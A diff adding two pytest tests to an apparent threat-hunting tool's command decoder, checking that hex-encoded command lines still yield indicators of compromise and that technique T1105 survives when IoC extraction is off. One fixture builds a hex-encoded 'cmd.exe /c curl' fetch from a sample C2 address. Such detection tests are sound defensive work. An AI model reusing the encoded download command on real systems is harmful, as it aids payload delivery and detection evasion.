@@ -80,6 +80,26 @@ def test_decode_command_plain_text_returns_not_decoded():
     assert out.get("iocs", []) == [] or "iocs" not in out
 
 
+def test_hex_only_command_recovers_ioc():
+    # hex payloads carry no base64 marker, but the decoder supports them — the cheap gate
+    # must let them through instead of silently dropping the C2 (Codex review of PR #21)
+    hexcmd = b"curl http://10.9.8.7/x".hex()
+    res = {"hits": {"hits": [{"_source": {"winlog": {"event_data": {"CommandLine": f"cmd.exe /c {hexcmd}"}}}}]}}
+    analysis = _client().analyze_search_results(res, context="hex encoded")
+    ips = [i for i in analysis["iocs_found"] if i["type"] == "ip"]
+    assert any(i["value"] == "10.9.8.7" for i in ips)
+    assert any(i["field"].startswith("decoded:") for i in ips)
+
+
+def test_decode_command_without_ioc_extraction_keeps_techniques():
+    # extract_iocs only names IoC extraction; the tool contract lists `techniques`
+    # independently, so disabling IoCs must not silently drop T1105 (Codex review of PR #21)
+    out = _client().decode_command(ENCODED_CMD, extract_iocs=False)
+    assert out["decoded"] is True
+    assert "iocs" not in out
+    assert "T1105" in {t["technique_id"] for t in out["techniques"]}
+
+
 def test_hunt_output_message_field_recovers_c2():
     # threat_hunt_search condensed sample_events carry the command in `message` (flat, no
     # _source, no structured command-line field) — the shape that regressed on the MCP path.
